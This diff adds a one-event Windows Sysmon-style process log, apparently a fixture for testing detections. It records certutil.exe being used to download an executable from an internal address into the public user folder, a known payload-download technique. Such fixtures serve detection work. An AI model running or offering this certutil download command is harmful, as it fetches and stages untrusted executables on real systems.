@@ -1,0 +1,10 @@
+[
+  {
+    "EventID": 1,
+    "Computer": "LR-WS01.lotus.internal",
+    "Image": "C:\\Windows\\System32\\certutil.exe",
+    "CommandLine": "certutil.exe -urlcache -split -f http://10.20.40.10/p.exe C:\\Users\\Public\\p.exe",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "OriginalFileName": "CertUtil.exe"
+  }
+]
